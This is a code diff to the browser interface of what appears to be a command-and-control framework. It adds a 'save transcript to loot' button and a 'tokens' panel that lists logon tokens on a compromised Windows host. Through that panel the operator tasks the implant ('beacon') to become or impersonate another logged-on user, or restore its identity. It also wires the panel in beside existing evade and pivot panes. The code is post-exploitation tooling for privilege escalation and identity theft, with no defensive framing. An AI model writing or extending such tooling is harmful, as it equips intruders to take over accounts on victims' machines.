@@ -3048,6 +3048,15 @@
     var row2 = toolRow();
     row2.appendChild(lineIn);
     row2.appendChild(elb("button", "send line", "", sendLine));
+    row2.appendChild(elb("button", "save transcript to loot", "", function () {
+      var text = out.textContent || "";
+      if (!text.trim()) { st.textContent = "nothing captured yet \u2014 save after a session has printed something"; return; }
+      var name = stampForName("session", a.id, "txt");
+      st.textContent = "saving transcript to loot as " + name + "\u2026";
+      saveToLoot(name, encText(text)).then(function () {
+        st.textContent = "saved transcript to loot as " + name;
+      }).catch(function (err) { st.textContent = "save failed: " + err.message; });
+    }));
     s.appendChild(row); s.appendChild(row2); s.appendChild(st); s.appendChild(out);
     return s;
   }
@@ -3371,6 +3380,92 @@
     return s;
   }
 
+  function tokensSection(a) {
+    var s = toolSection("tokens");
+    var out = toolPre();
+    out.style.maxHeight = "300px"; out.style.overflow = "auto";
+    var st = toolStatus("who is logged on here; become/once impersonate that user (Windows-only in effect)");
+    var box = el("div");
+    function parseTokens(text) {
+      var rows = [];
+      String(text || "").split("\n").forEach(function (line) {
+        if (!line.trim()) { return; }
+        var pid = line.slice(0, 8).trim();
+        var procName = line.slice(9, 29).trim();
+        var account = line.slice(30, 62).trim();
+        var session = line.slice(63).trim();
+        if (!/^\d+$/.test(pid) || !/^\d+$/.test(session)) {
+          var parts = line.trim().split(/\s+/);
+          if (parts.length < 4 || !/^\d+$/.test(parts[0]) || !/^\d+$/.test(parts[parts.length - 1])) { return; }
+          pid = parts[0]; procName = parts[1];
+          account = parts.slice(2, -1).join(" ");
+          session = parts[parts.length - 1];
+        }
+        rows.push({ pid: pid, procName: procName, account: account, session: session });
+      });
+      return rows;
+    }
+    function become(t, mode) {
+      var pid = Number(t.pid);
+      var what = mode === "become"
+        ? "Become " + t.account + " (pid " + pid + ", " + t.procName + ")? The beacon keeps this identity until you restore it."
+        : "Impersonate " + t.account + " (pid " + pid + ", " + t.procName + ") for the next task only?";
+      if (!confirmAct(what + " Windows-only in effect: elsewhere the beacon refuses.")) { return; }
+      out.style.display = "block";
+      out.textContent = "asking token " + mode + "\u2026";
+      runTask(a, "token", { mode: mode, pid: pid }).then(function (r) {
+        out.textContent = "token " + mode + " \u00b7 task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+        st.textContent = "token " + mode + " " + (r.text ? "done" : "failed (" + r.state + ")");
+      }).catch(function (err) { out.textContent = "error: " + err.message; st.textContent = "token " + mode + " failed"; });
+    }
+    var row = toolRow();
+    row.appendChild(elb("button", "list tokens", "", function () {
+      out.style.display = "block";
+      out.textContent = "asking for the token list\u2026";
+      runTask(a, "token", { mode: "list" }).then(function (r) {
+        clearNode(box);
+        var rows = parseTokens(r.text);
+        if (rows.length) {
+          var t = el("table");
+          var head = el("tr");
+          ["pid", "process", "account", "session", ""].forEach(function (h) { head.appendChild(el("th", h)); });
+          t.appendChild(head);
+          rows.forEach(function (tk) {
+            var tr = el("tr");
+            tr.appendChild(el("td", tk.pid));
+            tr.appendChild(el("td", tk.procName));
+            tr.appendChild(el("td", tk.account));
+            tr.appendChild(el("td", tk.session));
+            var td = el("td");
+            td.appendChild(elb("button", "become", "", function () { become(tk, "become"); }));
+            td.appendChild(elb("button", "once", "", function () { become(tk, "impersonate"); }));
+            tr.appendChild(td);
+            t.appendChild(tr);
+          });
+          box.appendChild(t);
+        } else {
+          box.appendChild(el("pre", r.text || r.err || "(empty)", "out"));
+        }
+        out.textContent = "task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+        st.textContent = rows.length + " tokens \u00b7 task " + r.tid;
+      }).catch(function (err) { out.textContent = "error: " + err.message; st.textContent = "list failed"; });
+    }));
+    row.appendChild(elb("button", "restore identity", "", function () {
+      if (!confirmAct("Restore the beacon's own identity? If it is impersonating another user, it stops.")) { return; }
+      out.style.display = "block";
+      out.textContent = "asking restore identity\u2026";
+      runTask(a, "token", { mode: "restore" }).then(function (r) {
+        out.textContent = "restore identity \u00b7 task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+        st.textContent = "restore identity " + (r.text ? "done" : "failed (" + r.state + ")");
+      }).catch(function (err) { out.textContent = "error: " + err.message; st.textContent = "restore identity failed"; });
+    }));
+    s.appendChild(row);
+    s.appendChild(st);
+    s.appendChild(box);
+    s.appendChild(out);
+    return s;
+  }
+
   function addToolsToBeacon(a, pane) {
     pane.appendChild(procsSection(a));
     pane.appendChild(filesSection(a));
@@ -3386,6 +3481,7 @@
     pane.appendChild(aiSection(a));
     pane.appendChild(evadeSection(a));
     pane.appendChild(pivotSection(a));
+    pane.appendChild(tokensSection(a));
   }
 
   // ---- the loot pane ------------------------------------------------------
